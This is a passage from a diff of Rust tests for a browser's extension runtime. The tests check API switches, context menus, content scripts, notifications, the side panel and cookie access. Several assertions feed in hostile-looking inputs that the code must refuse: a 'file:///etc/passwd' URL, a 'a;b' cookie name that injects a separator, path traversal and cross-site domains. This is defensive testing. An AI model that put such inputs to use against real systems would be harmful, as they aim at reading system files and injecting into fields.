@@ -104,14 +104,14 @@ fn a_new_plain_package_runs_on_tarns_runtime_when_it_fits_and_its_updates_stay_p
     assert_eq!(place(Some(&installed(true)), true), Ok(true));
     assert_eq!(place(Some(&installed(false)), true), Ok(false), "an install already on WebKit keeps WebKit and its storage");
     assert_eq!(place(Some(&installed(false)), false), Ok(true));
-    write(r#"{"manifest_version":3,"name":"C","version":"2","permissions":["scripting"]}"#);
+    write(r#"{"manifest_version":3,"name":"C","version":"2","permissions":["history"]}"#);
     assert_eq!(place(None, true), Ok(false), "needs more than the subset: WebKit's own extensions");
     assert_eq!(place(Some(&installed(false)), true), Ok(false));
     let refused = place(Some(&installed(true)), true).unwrap_err();
-    assert!(refused.contains("scripting") && refused.contains("installed version stays"), "{refused}");
-    assert!(place(None, false).unwrap_err().contains("scripting"));
-    write(r#"{"manifest_version":3,"name":"T","version":"1","permissions":["scripting"],"browser_specific_settings":{"tarn":{"runtime":1}}}"#);
-    assert!(place(None, true).unwrap_err().contains("scripting"), "a package that asks for Tarn's runtime never falls back");
+    assert!(refused.contains("history") && refused.contains("installed version stays"), "{refused}");
+    assert!(place(None, false).unwrap_err().contains("history"));
+    write(r#"{"manifest_version":3,"name":"T","version":"1","permissions":["history"],"browser_specific_settings":{"tarn":{"runtime":1}}}"#);
+    assert!(place(None, true).unwrap_err().contains("history"), "a package that asks for Tarn's runtime never falls back");
 }
 
 #[test]
@@ -1608,4 +1608,757 @@ fn the_action_can_be_turned_off_and_asked_for_its_popup_and_text_colour() {
     assert_eq!(call(&mut w, "action.getPopup", json!([{}])).1, "");
     assert!(call(&mut w, "action.setBadgeTextColor", json!([{"color": [1, 2, 3, 255]}])).0);
     assert_eq!(call(&mut w, "action.getBadgeTextColor", json!([{}])).1, json!([1, 2, 3, 255]));
+}
+
+#[test]
+fn api_switches_start_on_and_keep_only_known_apis() {
+    assert!(APIS.iter().all(|(api, on)| api_on("", api) == *on));
+    let off = set_api("", "storage", false);
+    assert!(!api_on(&off, "storage") && api_on(&off, "alarms"));
+    let back = set_api(&off, "storage", true);
+    assert_eq!(back, "storage=on");
+    let dnr = set_api("junk=off\nalarms=off", "declarativeNetRequestWithHostAccess", false);
+    assert_eq!(dnr, "alarms=off\ndeclarativeNetRequest=off");
+    assert!(!api_on(&dnr, "declarativeNetRequestWithHostAccess") && !api_on(&dnr, "declarativeNetRequest"));
+    assert!(api_on("", "tabs"), "an API without a switch stays as its manifest says");
+}
+
+#[test]
+fn a_switched_off_api_runs_as_if_the_manifest_lacked_it() {
+    let (_dir, mut package) = package(json!({"permissions": ["storage", "alarms", "declarativeNetRequest"]}));
+    let confirmed = InstalledExtension { permissions: "storage\nalarms\ndeclarativeNetRequestWithHostAccess\ntabs\n*://*/*".into(), ..row("file", false) };
+    assert_eq!(switches(&confirmed), [("storage", true), ("alarms", true), ("declarativeNetRequest", true)]);
+    let off = InstalledExtension { api_switches: set_api("", "alarms", false), ..confirmed };
+    assert_eq!(switches(&off), [("storage", true), ("alarms", false), ("declarativeNetRequest", true)]);
+    assert!(package.rules.content_rules(&Scope::Hosts(vec!["shop.test".into()])).is_some());
+    let switches = set_api(&set_api("", "storage", false), "declarativeNetRequest", false);
+    package.switch_off(&switches);
+    assert!(!package.manifest.storage && package.manifest.alarms && package.manifest.rule_files.is_empty());
+    assert!(package.rules.content_rules(&Scope::Hosts(vec!["shop.test".into()])).is_none(), "no rule list is attached");
+    assert!(package.scripts.bootstrap.contains(r#""storage":false"#));
+    let mut w = world(json!({}));
+    let set = json!({"id": 1, "call": "storage.local.set", "args": [{"a": 1}]});
+    assert!(posts(&w.send(CONTENT, set.clone(), Instant::now()))[0].1["error"].is_null(), "on, the call is answered");
+    w.package.switch_off(&switches);
+    w.router.add(&w.package);
+    assert!(posts(&w.send(CONTENT, set, Instant::now()))[0].1["error"].is_string(), "the call fails like a missing permission");
+}
+
+impl World {
+    /// The background page started and ready; returns what it heard once ready.
+    fn ready(&mut self, now: Instant) -> Vec<(Target, Value)> {
+        self.router.page_opened(ID, PageKind::Background, now);
+        posts(&self.send(BACKGROUND, json!({"id": null, "call": "ready", "args": []}), now))
+    }
+
+    fn call(&mut self, call: &str, args: Value, now: Instant) -> Value {
+        let out = posts(&self.send(BACKGROUND, json!({"id": 9, "call": call, "args": args}), now));
+        out.into_iter().find(|(_, v)| v["id"] == 9).map_or(Value::Null, |(_, v)| v)
+    }
+}
+
+#[test]
+fn context_menu_items_show_only_on_granted_pages_and_clicks_reach_the_background() {
+    use super::router::{MAX_MENU_ITEMS, MenuContext, MenuKind};
+    let mut w = world(json!({"permissions": ["declarativeNetRequest", "contextMenus"]}));
+    let now = Instant::now();
+    w.ready(now);
+    assert_eq!(w.call("contextMenus.create", json!([{"id": "look", "title": "Look up %s", "contexts": ["selection"]}]), now)["result"], "look");
+    assert_eq!(w.call("contextMenus.create", json!([{"id": 7, "title": "Page"}]), now)["result"], 7);
+    assert!(w.call("contextMenus.create", json!([{"id": "sub", "parentId": 7, "title": "Sub", "type": "checkbox"}]), now)["error"].is_null());
+    for bad in [
+        json!({"id": "look", "title": "Again"}),
+        json!({"id": "x", "parentId": "none", "title": "X"}),
+        json!({"id": "x", "title": "X", "onclick": 1}),
+        json!({"id": "x"}),
+        json!({"id": "x", "title": "X", "contexts": ["tab"]}),
+        json!({"id": "x", "title": "X", "documentUrlPatterns": ["file:///*"]}),
+    ] {
+        assert!(w.call("contextMenus.create", json!([bad]), now)["error"].is_string(), "{bad}");
+    }
+    let tabs = w.tabs.clone();
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: None, now };
+    let selected = MenuContext { page: Some(url("https://www.shop.test/cart")), selection: Some("green tea".into()), ..MenuContext::default() };
+    let menu = w.router.menu(&selected, &env);
+    assert_eq!(menu.len(), 1);
+    assert_eq!((menu[0].2.len(), menu[0].2[0].id.as_str(), menu[0].2[0].title.as_str()), (1, "look", "Look up green tea"));
+    let page = MenuContext { page: Some(url("https://www.shop.test/cart")), ..MenuContext::default() };
+    let entries = &w.router.menu(&page, &env)[0].2;
+    assert_eq!(entries.iter().map(|e| (e.id.as_str(), e.depth, e.kind)).collect::<Vec<_>>(), [("7", 0, MenuKind::Normal), ("sub", 1, MenuKind::Checkbox)]);
+    assert!(w.router.menu(&MenuContext { page: Some(url("https://bank.test/")), ..MenuContext::default() }, &env).is_empty(), "an ungranted page shows none");
+    let locked = Env { locked: &|_| true, ..env };
+    assert!(w.router.menu(&page, &locked).is_empty(), "a Lockdown page shows none");
+    let out = posts(&w.router.menu_clicked(ID, "sub", &page, &tabs[0], &env));
+    let (to, event) = &out[0];
+    assert_eq!(*to, Target::Page(PageKind::Background));
+    assert_eq!(event["event"], "contextMenus.onClicked");
+    assert_eq!(event["args"][0]["menuItemId"], "sub");
+    assert_eq!(event["args"][0]["parentMenuItemId"], 7);
+    assert_eq!((event["args"][0]["checked"].as_bool(), event["args"][0]["wasChecked"].as_bool()), (Some(true), Some(false)));
+    assert_eq!(event["args"][1]["url"], "https://www.shop.test/cart");
+    assert!(w.router.menu_clicked(ID, "look", &page, &tabs[0], &env).is_empty(), "an entry not shown there cannot be clicked");
+    assert!(w.router.menu_clicked(ID, "sub", &page, &tabs[1], &Env { access: &|_, _| Access::Denied, ..env }).is_empty());
+    assert!(w.call("contextMenus.remove", json!([7]), now)["error"].is_null());
+    assert!(w.call("contextMenus.update", json!(["sub", {"title": "S"}]), now)["error"].is_string(), "removing a parent removes its children");
+    for n in 0..MAX_MENU_ITEMS {
+        w.call("contextMenus.create", json!([{"id": n + 100, "title": "n"}]), now);
+    }
+    assert!(w.call("contextMenus.create", json!([{"id": "over", "title": "n"}]), now)["error"].is_string());
+    assert!(w.call("contextMenus.removeAll", json!([]), now)["error"].is_null());
+    assert!(w.router.menu(&page, &env).is_empty());
+}
+
+#[test]
+fn a_tab_keeps_a_page_menu_that_lists_what_the_router_lists_on_its_own_origin_only() {
+    use super::router::{MenuContext, PageMenu};
+    let mut w = world(json!({"permissions": ["declarativeNetRequest", "contextMenus"]}));
+    let now = Instant::now();
+    w.ready(now);
+    let title = "Pa\u{202E}ge\u{200B}\u{00AD}\u{FE0F} %s";
+    w.call("contextMenus.create", json!([{"id": "p", "title": title, "contexts": ["all"], "targetUrlPatterns": ["https://*.shop.test/*"]}]), now);
+    w.call("contextMenus.create", json!([{"id": 2, "parentId": "p", "title": "Mode", "type": "radio", "checked": true, "contexts": ["all"]}]), now);
+    let tabs = w.tabs.clone();
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: None, now };
+    let page = url("https://www.shop.test/cart");
+    let kept = PageMenu::from_json(&w.router.page_menu(&page, &env).to_json());
+    assert_eq!(kept, w.router.page_menu(&page, &env), "the prop carries the list unchanged");
+    let at = MenuContext {
+        page: Some(url("https://www.shop.test/other")),
+        link: Some(url("https://a.shop.test/x")),
+        selection: Some("tea".into()),
+        ..MenuContext::default()
+    };
+    let groups = kept.entries(&at);
+    assert_eq!(groups, w.router.menu(&at, &env));
+    assert_eq!(
+        groups[0].2.iter().map(|e| (e.title.as_str(), e.depth, e.checked)).collect::<Vec<_>>(),
+        [("Page tea", 0, false), ("Mode", 1, true)],
+        "no bidi, invisible or control characters"
+    );
+    assert!(kept.entries(&MenuContext { link: Some(url("https://bank.test/")), ..at.clone() }).is_empty(), "targetUrlPatterns");
+    assert!(kept.entries(&MenuContext { page: Some(url("https://bank.test/")), ..at.clone() }).is_empty(), "another origin than it was made for");
+    assert!(w.router.page_menu(&url("https://bank.test/"), &env).to_json().is_null(), "an ungranted page keeps nothing");
+    assert!(w.router.page_menu(&page, &Env { locked: &|_| true, ..env }).to_json().is_null(), "nor a page at Lockdown");
+    let forged = json!({"page": "https://www.shop.test/", "installs": [{"id": ID, "title": "T", "items": [{"id": "x", "title": "X", "documentUrlPatterns": ["file:///*"]}, {"id": "y", "title": "Y", "contexts": ["link"]}, {"id": "y", "parentId": "y", "title": "Again", "contexts": ["link"]}]}]});
+    assert_eq!(
+        PageMenu::from_json(&forged).entries(&at)[0].2.iter().map(|e| e.id.as_str()).collect::<Vec<_>>(),
+        ["y"],
+        "each item is checked again, a repeated id dropped"
+    );
+}
+
+#[test]
+fn commands_list_their_keys_and_reach_the_background() {
+    let mut w = world(json!({"commands": {"toggle": {"suggested_key": {"default": "Alt+Shift+D"}, "description": "Toggle"}, "_execute_action": {}}}));
+    let now = Instant::now();
+    w.ready(now);
+    let all = w.call("commands.getAll", json!([]), now)["result"].clone();
+    let toggle = all.as_array().unwrap().iter().find(|c| c["name"] == "toggle").unwrap().clone();
+    assert_eq!(toggle["description"], "Toggle");
+    assert!(toggle["shortcut"].as_str().is_some_and(|s| s.ends_with('D')));
+    let tabs = w.tabs.clone();
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: None, now };
+    let out = posts(&w.router.command(ID, "toggle", Some(&tabs[1]), &env));
+    assert_eq!(out[0].1["event"], "commands.onCommand");
+    assert_eq!(out[0].1["args"][0], "toggle");
+    assert!(out[0].1["args"][1].get("url").is_none(), "an ungranted tab is listed without its address");
+    assert!(w.router.command(ID, "_execute_action", None, &env).is_empty(), "the shell clicks the action itself");
+    assert!(w.router.command(ID, "other", None, &env).is_empty());
+    assert!(posts(&w.send(CONTENT, json!({"id": 1, "call": "commands.getAll", "args": []}), now))[0].1["error"].is_string());
+}
+
+#[test]
+fn registered_content_scripts_run_where_granted_from_the_next_document() {
+    let (_dir, mut package) = package(json!({"permissions": ["declarativeNetRequest", "scripting"]}));
+    let store = Store::open_in_memory().unwrap();
+    let mut router = Router::new(store.create_profile("P", "SEED", false).unwrap().id);
+    router.add(&package);
+    let tabs = [TabInfo { id: 1, url: Some(url("https://www.shop.test/")), shown: true, ..TabInfo::default() }];
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: Some(&store), now: Instant::now() };
+    let call = |router: &mut Router, call: &str, args: Value| {
+        let out =
+            router.handle(&Sender { install_id: ID.into(), from: BACKGROUND, origin: None }, &json!({"id": 3, "call": call, "args": args}).to_string(), &env);
+        let changed = out.contains(&Out::ScriptsChanged(ID.into()));
+        (posts(&out).into_iter().find(|(_, v)| v["id"] == 3).unwrap().1, changed)
+    };
+    let script = json!([{"id": "news", "matches": ["*://*.news.test/*"], "js": ["f.js"], "css": ["c.css"], "runAt": "document_start", "allFrames": true}]);
+    let (done, changed) = call(&mut router, "scripting.registerContentScripts", json!([script.clone()]));
+    assert!(done["error"].is_null() && changed, "{done}");
+    assert!(call(&mut router, "scripting.registerContentScripts", json!([script])).0["error"].is_string(), "a duplicate id is refused");
+    for bad in [
+        json!([{"id": "_x", "matches": ["*://*/*"], "js": ["f.js"]}]),
+        json!([{"id": "x", "matches": ["*://*/*"], "js": ["../f.js"]}]),
+        json!([{"id": "x", "matches": ["*://*/*"], "js": ["missing.js"]}]),
+        json!([{"id": "x", "matches": ["*://*/*"], "js": ["f.js"], "world": "USER_SCRIPT"}]),
+        json!([{"id": "x", "matches": [], "js": ["f.js"]}]),
+    ] {
+        assert!(call(&mut router, "scripting.registerContentScripts", json!([bad.clone()])).0["error"].is_string(), "{bad}");
+    }
+    let (listed, _) = call(&mut router, "scripting.getRegisteredContentScripts", json!([{}]));
+    assert_eq!(listed["result"][0]["id"], "news");
+    assert_eq!(listed["result"][0]["runAt"], "document_start");
+    assert!(
+        call(&mut router, "scripting.executeScript", json!([{"target": {"tabId": 1, "frameIds": [3]}, "files": ["f.js"]}])).0["error"]
+            .as_str()
+            .is_some_and(|e| e.contains("top frame"))
+    );
+    package.set_registered(router.registered(ID));
+    assert_eq!(package.scripts.scripts.len(), 3);
+    assert_eq!(package.scripts.scripts[2].js, ["window.f = 1;"]);
+    let nav = |u: &str| (url(u), url(u));
+    let (frame, top) = nav("https://a.news.test/x");
+    let news = frame_decision(&package, &NORMAL, &FrameNav { url: &frame, top: &top, main_frame: true }, |_| Access::Granted);
+    assert_eq!(news.run, [2], "the registered script runs where its matches and a grant meet");
+    let other = json!([[{"id": "other", "matches": ["*://*.other.test/*"], "js": ["f.js"]}]]);
+    assert!(call(&mut router, "scripting.registerContentScripts", other).0["error"].is_null());
+    package.set_registered(router.registered(ID));
+    assert!(!package.manifest.wants_host("x.other.test"), "registering widens no site the install may be granted");
+    assert!(call(&mut router, "scripting.unregisterContentScripts", json!([{"ids": ["other"]}])).0["error"].is_null());
+    let none = frame_decision(&package, &NORMAL, &FrameNav { url: &frame, top: &top, main_frame: true }, |_| Access::Denied);
+    assert!(none.run.is_empty());
+    let (gone, changed) = call(&mut router, "scripting.unregisterContentScripts", json!([{"ids": ["news"]}]));
+    assert!(gone["error"].is_null() && changed);
+    package.set_registered(router.registered(ID));
+    assert_eq!(package.scripts.scripts.len(), 2);
+}
+
+#[test]
+fn switched_off_scripting_menus_and_commands_are_missing() {
+    let (_dir, mut package) = package(json!({"permissions": ["declarativeNetRequest", "scripting", "contextMenus"], "commands": {"toggle": {}}}));
+    let switches = ["scripting", "contextMenus", "commands"].iter().fold(String::new(), |s, api| set_api(&s, api, false));
+    package.switch_off(&switches);
+    assert!(!package.manifest.scripting && !package.manifest.context_menus && package.manifest.commands.is_empty());
+    assert!(package.scripts.bootstrap.contains(r#""scripting":false"#) && package.scripts.bootstrap.contains(r#""contextMenus":false"#));
+    let mut w = world(json!({"permissions": ["declarativeNetRequest", "scripting", "contextMenus"], "commands": {"toggle": {}}}));
+    let now = Instant::now();
+    w.ready(now);
+    assert!(w.call("contextMenus.create", json!([{"id": "a", "title": "A"}]), now)["error"].is_null(), "on, the call is answered");
+    w.package.switch_off(&switches);
+    w.router.add(&w.package);
+    assert!(w.call("contextMenus.create", json!([{"id": "b", "title": "B"}]), now)["error"].is_string());
+    assert!(w.call("scripting.getRegisteredContentScripts", json!([{}]), now)["error"].is_string());
+    assert!(w.call("scripting.executeScript", json!([{"target": {"tabId": 1}, "files": ["f.js"]}]), now)["error"].is_string());
+    assert_eq!(w.call("commands.getAll", json!([]), now)["result"], json!([]));
+}
+
+const SWITCHED: &[&str] = &["webNavigation", "notifications", "sidePanel", "cookies", "downloads", "identity"];
+
+fn switched_world() -> World {
+    let mut permissions = vec!["declarativeNetRequest"];
+    permissions.extend(SWITCHED);
+    world(json!({"permissions": permissions, "side_panel": {"default_path": "popup.html"}}))
+}
+
+fn all_on(w: &mut World) {
+    let on = SWITCHED.iter().fold(String::new(), |s, a| set_api(&s, a, true));
+    w.package.switch_off(&on);
+    w.router.add(&w.package);
+}
+
+#[test]
+fn newer_apis_start_in_their_default_and_fail_like_a_missing_permission_when_off() {
+    let mut w = switched_world();
+    let (apis, _) = w.package.manifest.consent();
+    assert!(SWITCHED.iter().all(|a| apis.iter().any(|b| b == a)), "the install prompt lists each: {apis:?}");
+    let shown: Vec<String> = SWITCHED.iter().map(|a| starting(a)).collect();
+    assert_eq!(shown, ["webNavigation (off)", "notifications (on)", "sidePanel (on)", "cookies (off)", "downloads (off)", "identity (off)"]);
+    w.package.switch_off("");
+    assert_eq!(w.package.off, ["webNavigation", "cookies", "downloads", "identity"]);
+    assert!(
+        w.package.bootstrap(true).contains(r#""apis":["webNavigation","notifications","sidePanel","cookies","downloads","identity"]"#),
+        "the namespaces stay"
+    );
+    w.router.add(&w.package);
+    let now = Instant::now();
+    w.ready(now);
+    let calls = [
+        ("webNavigation.getAllFrames", json!([{"tabId": 1}])),
+        ("cookies.get", json!([{"url": "https://www.shop.test/", "name": "a"}])),
+        ("downloads.download", json!([{"url": "https://www.shop.test/f.zip"}])),
+        ("identity.launchWebAuthFlow", json!([{"url": "https://auth.test/", "interactive": true}])),
+    ];
+    for (call, args) in &calls {
+        let error = w.call(call, args.clone(), now)["error"].as_str().unwrap_or_default().to_owned();
+        assert!(error.contains("switched off"), "{call}: {error}");
+    }
+    assert!(w.call("notifications.getAll", json!([]), now)["error"].is_null(), "notifications start on");
+    assert!(w.call("sidePanel.getOptions", json!([{}]), now)["error"].is_null(), "sidePanel starts on");
+    all_on(&mut w);
+    assert!(w.call("webNavigation.getAllFrames", json!([{"tabId": 1}]), now)["error"].is_null());
+    let off = SWITCHED.iter().fold(String::new(), |s, a| set_api(&s, a, false));
+    w.package.switch_off(&off);
+    w.router.add(&w.package);
+    assert!(w.call("notifications.getAll", json!([]), now)["error"].as_str().is_some_and(|e| e.contains("switched off")));
+    assert!(w.router.side_panel(ID).is_none(), "off, no side panel opens");
+    let content = posts(&w.send(CONTENT, json!({"id": 1, "call": "cookies.get", "args": [{}]}), now));
+    assert!(content[0].1["error"].as_str().is_some_and(|e| e.contains("not available")), "never from a content script");
+    let (_dir, plain) = package(json!({}));
+    let mut r = Router::new(1);
+    r.add(&plain);
+    let sender = Sender { install_id: ID.into(), from: BACKGROUND, origin: None };
+    let out = posts(&r.handle(&sender, &json!({"id": 2, "call": "cookies.get", "args": [{}]}).to_string(), &env_of(&w.tabs, now)));
+    assert!(out[0].1["error"].as_str().is_some_and(|e| e.contains("not available")), "without the permission there is nothing to call");
+}
+
+#[test]
+fn web_navigation_reports_main_frame_loads_of_granted_tabs_only() {
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    let changed = |w: &mut World| {
+        let env = Env { locked: &|_| false, tabs: &w.tabs, access: &granted, store: Some(&w.store), now };
+        let out = posts(&w.router.tabs_changed(&env));
+        out.into_iter().map(|(_, v)| v).filter(|v| v["event"].as_str().is_some_and(|e| e.starts_with("webNavigation."))).collect::<Vec<_>>()
+    };
+    assert!(changed(&mut w).is_empty());
+    w.tabs[0].url = Some(url("https://www.shop.test/next"));
+    w.tabs[0].loading = true;
+    w.tabs[1].url = Some(url("https://bank.test/next"));
+    w.tabs[1].loading = true;
+    let started = changed(&mut w);
+    let names: Vec<&str> = started.iter().map(|v| v["event"].as_str().unwrap()).collect();
+    assert_eq!(names, ["webNavigation.onBeforeNavigate", "webNavigation.onCommitted"], "the ungranted bank tab raises nothing");
+    assert_eq!((started[0]["args"][0]["tabId"].as_u64(), started[0]["args"][0]["frameId"].as_u64()), (Some(1), Some(0)));
+    w.tabs[0].loading = false;
+    w.tabs[1].loading = false;
+    let names: Vec<String> = changed(&mut w).iter().map(|v| v["event"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names, ["webNavigation.onDOMContentLoaded", "webNavigation.onCompleted"]);
+    assert_eq!(w.call("webNavigation.getFrame", json!([{"tabId": 1, "frameId": 0}]), now)["result"]["url"], "https://www.shop.test/next");
+    assert!(w.call("webNavigation.getAllFrames", json!([{"tabId": 2}]), now)["result"].is_null(), "no frames of an ungranted tab");
+    w.tabs[0].url = Some(url("https://www.shop.test/next#part"));
+    let names: Vec<String> = changed(&mut w).iter().map(|v| v["event"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names, ["webNavigation.onReferenceFragmentUpdated"], "a fragment change loads nothing");
+    w.tabs[0].url = Some(url("https://www.shop.test/pushed"));
+    let names: Vec<String> = changed(&mut w).iter().map(|v| v["event"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names, ["webNavigation.onHistoryStateUpdated"], "history.pushState loads nothing");
+    w.router.navigated(1, "", None);
+    w.tabs[0].url = Some(url("https://www.shop.test/loaded"));
+    let names: Vec<String> = changed(&mut w).iter().map(|v| v["event"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names[0], "webNavigation.onBeforeNavigate", "a committed document between two listings is a load");
+    w.router.navigated(1, "", None);
+    assert!(changed(&mut w).is_empty(), "a reload the listings missed");
+    w.tabs[0].url = Some(url("https://www.shop.test/loaded#part"));
+    let names: Vec<String> = changed(&mut w).iter().map(|v| v["event"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names, ["webNavigation.onReferenceFragmentUpdated"], "a listing consumes every commit before it");
+    w.package.switch_off(&set_api("", "webNavigation", false));
+    w.router.add(&w.package);
+    w.tabs[0].url = Some(url("https://www.shop.test/third"));
+    assert!(changed(&mut w).is_empty(), "off, no event");
+}
+
+#[test]
+fn notifications_name_their_extension_are_limited_and_never_shown_in_a_private_profile() {
+    use super::router::MAX_NOTIFY;
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    let out = w.send(
+        BACKGROUND,
+        json!({"id": 9, "call": "notifications.create", "args": ["n1", {"type": "basic", "iconUrl": "i.png", "title": "Hello", "message": "World"}]}),
+        now,
+    );
+    let notify = Out::Notify { install_id: ID.into(), id: "n1".into(), source: "Shop Helper".into(), title: "Hello".into(), message: "World".into() };
+    assert!(out.contains(&notify), "{out:?}");
+    assert!(w.call("notifications.create", json!([{"type": "image", "title": "T", "message": "M"}]), now)["error"].is_string());
+    assert!(w.call("notifications.create", json!([{"title": "T", "message": "M", "buttons": []}]), now)["error"].is_string());
+    assert!(w.call("notifications.create", json!([{"title": "T"}]), now)["error"].is_string());
+    assert_eq!(w.call("notifications.getAll", json!([]), now)["result"], json!({"n1": true}));
+    let tabs = w.tabs.clone();
+    let store = Store::open_in_memory().unwrap();
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: Some(&store), now };
+    let clicked = posts(&w.router.notification_event(ID, "n1", true, &env));
+    assert_eq!((clicked[0].1["event"].as_str(), clicked[0].1["args"][0].as_str()), (Some("notifications.onClicked"), Some("n1")));
+    assert!(w.router.notification_event(ID, "unknown", true, &env).is_empty());
+    let cleared = w.send(BACKGROUND, json!({"id": 9, "call": "notifications.clear", "args": ["n1"]}), now);
+    assert!(cleared.contains(&Out::Unnotify { install_id: ID.into(), id: "n1".into() }));
+    for n in 1..MAX_NOTIFY {
+        assert!(w.call("notifications.create", json!([format!("x{n}"), {"title": "T", "message": "M"}]), now)["error"].is_null());
+    }
+    assert!(w.call("notifications.create", json!([{"title": "T", "message": "M"}]), now)["error"].is_string(), "at most MAX_NOTIFY a minute");
+    assert!(w.call("notifications.update", json!(["x1", {"title": "T", "message": "M"}]), now)["error"].is_string(), "showing one again counts too");
+    let private = Env { store: None, ..env };
+    let sender = Sender { install_id: ID.into(), from: BACKGROUND, origin: None };
+    let call = json!({"id": 4, "call": "notifications.create", "args": [{"title": "T", "message": "M"}]}).to_string();
+    let out = posts(&w.router.handle(&sender, &call, &private));
+    assert!(out[0].1["error"].as_str().is_some_and(|e| e.contains("private")));
+}
+
+#[test]
+fn the_side_panel_opens_from_its_own_files_and_can_take_the_action_click() {
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    assert_eq!(w.router.side_panel(ID), Some("popup.html"));
+    assert!(w.call("sidePanel.setOptions", json!([{"path": "../x.html"}]), now)["error"].is_string());
+    assert!(w.call("sidePanel.setOptions", json!([{"path": "missing.html"}]), now)["error"].is_string());
+    assert!(w.call("sidePanel.setOptions", json!([{"tabId": 1, "path": "options.html"}]), now)["error"].is_string());
+    assert!(w.call("sidePanel.setOptions", json!([{"path": "options.html#a"}]), now)["error"].is_null());
+    assert_eq!(w.call("sidePanel.getOptions", json!([{}]), now)["result"], json!({"path": "options.html#a", "enabled": true}));
+    let open = json!({"id": 3, "call": "sidePanel.open", "args": [{}]});
+    assert!(posts(&w.send(BACKGROUND, open.clone(), now))[0].1["error"].as_str().is_some_and(|e| e.contains("gesture")), "not on its own");
+    let popup = From::Page(PageKind::Popup);
+    w.router.page_opened(ID, PageKind::Popup, now);
+    assert!(w.send(popup, open.clone(), now).contains(&Out::OpenSidePanel(ID.into())), "from its popup");
+    let tabs = w.tabs.clone();
+    w.router.clicked(ID, &tabs[0], &env_of(&tabs, now));
+    assert!(w.send(BACKGROUND, open.clone(), now).contains(&Out::OpenSidePanel(ID.into())), "right after the user clicked its button");
+    assert!(posts(&w.send(BACKGROUND, open.clone(), now))[0].1["error"].is_string(), "the click is used up");
+    w.router.clicked(ID, &tabs[0], &env_of(&tabs, now));
+    let late = now + super::router::GESTURE_WINDOW;
+    assert!(posts(&w.send(BACKGROUND, open, late))[0].1["error"].is_string(), "nor long after it");
+    assert!(w.call("sidePanel.setPanelBehavior", json!([{"openPanelOnActionClick": true}]), now)["error"].is_null());
+    assert_eq!(w.router.clicked(ID, &tabs[0], &env_of(&tabs, now)), [Out::OpenSidePanel(ID.into())]);
+    assert!(w.router.popup(ID).is_none(), "the click opens the panel, not a popup");
+    let out = w.send(BACKGROUND, json!({"id": 9, "call": "sidePanel.setOptions", "args": [{"enabled": false}]}), now);
+    assert!(out.contains(&Out::CloseSidePanel(ID.into())), "disabling closes the open panel");
+    assert!(w.router.side_panel(ID).is_none());
+    assert!(w.call("sidePanel.open", json!([{}]), now)["error"].is_string());
+    w.call("sidePanel.setOptions", json!([{"enabled": true}]), now);
+    w.package.switch_off(&set_api("", "sidePanel", false));
+    w.router.add(&w.package);
+    assert_eq!(w.call("sidePanel.getOptions", json!([{}]), now)["result"]["enabled"], false, "switched off, it reports disabled");
+    assert!(w.call("sidePanel.setOptions", json!([{"enabled": true}]), now)["error"].is_string());
+}
+
+fn cookie(name: &str, domain: &str, host_only: bool) -> engine::cookies::Cookie {
+    engine::cookies::Cookie {
+        name: name.into(),
+        value: "v".into(),
+        domain: domain.into(),
+        host_only,
+        path: "/".into(),
+        secure: true,
+        http_only: true,
+        same_site: engine::cookies::SameSite::Lax,
+        expires: None,
+        partitioned: false,
+    }
+}
+
+fn cookie_request(out: &[Out]) -> Option<(u64, super::router::CookieOp)> {
+    out.iter().find_map(|o| match o {
+        Out::Cookies { request, op, .. } => Some((*request, op.clone())),
+        _ => None,
+    })
+}
+
+#[test]
+fn cookies_reach_only_granted_hosts_of_the_profiles_own_store() {
+    use super::router::CookieOp;
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    let jar = [cookie("a", "www.shop.test", true), cookie("b", "shop.test", false), cookie("c", "bank.test", true)];
+    let tabs = w.tabs.clone();
+    let store = Store::open_in_memory().unwrap();
+    let env = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: Some(&store), now };
+    let all = w.send(BACKGROUND, json!({"id": 9, "call": "cookies.getAll", "args": [{}]}), now);
+    let (id, op) = cookie_request(&all).unwrap();
+    assert_eq!(op, CookieOp::Read);
+    let listed = posts(&w.router.cookies_read(id, &jar, &env));
+    let names: Vec<&str> = listed[0].1["result"].as_array().unwrap().iter().map(|c| c["name"].as_str().unwrap()).collect();
+    assert_eq!(names, ["a", "b"], "bank.test is not granted");
+    assert_eq!(listed[0].1["result"][1]["domain"], ".shop.test");
+    for (domain, expected) in [("shop.test", vec!["a", "b"]), ("www.shop.test", vec!["a"])] {
+        let by_domain = w.send(BACKGROUND, json!({"id": 9, "call": "cookies.getAll", "args": [{"domain": domain}]}), now);
+        let (id, _) = cookie_request(&by_domain).unwrap();
+        let found = posts(&w.router.cookies_read(id, &jar, &env));
+        let names: Vec<&str> = found[0].1["result"].as_array().unwrap().iter().map(|c| c["name"].as_str().unwrap()).collect();
+        assert_eq!(names, expected, "a domain lists its own cookies and its subdomains', never its parents'");
+    }
+    let get = w.send(BACKGROUND, json!({"id": 9, "call": "cookies.get", "args": [{"url": "https://www.shop.test/x", "name": "b"}]}), now);
+    let (id, _) = cookie_request(&get).unwrap();
+    assert_eq!(posts(&w.router.cookies_read(id, &jar, &env))[0].1["result"]["name"], "b");
+    for bad in [
+        json!({"url": "https://bank.test/", "name": "c"}),
+        json!({"url": "https://www.shop.test/", "name": "a", "storeId": "1"}),
+        json!({"url": "file:///etc/passwd", "name": "a"}),
+    ] {
+        assert!(w.call("cookies.get", json!([bad.clone()]), now)["error"].is_string(), "{bad}");
+    }
+    for bad in [
+        json!({"url": "https://www.shop.test/", "name": "a;b", "value": "v"}),
+        json!({"url": "https://www.shop.test/", "name": "a", "domain": "bank.test"}),
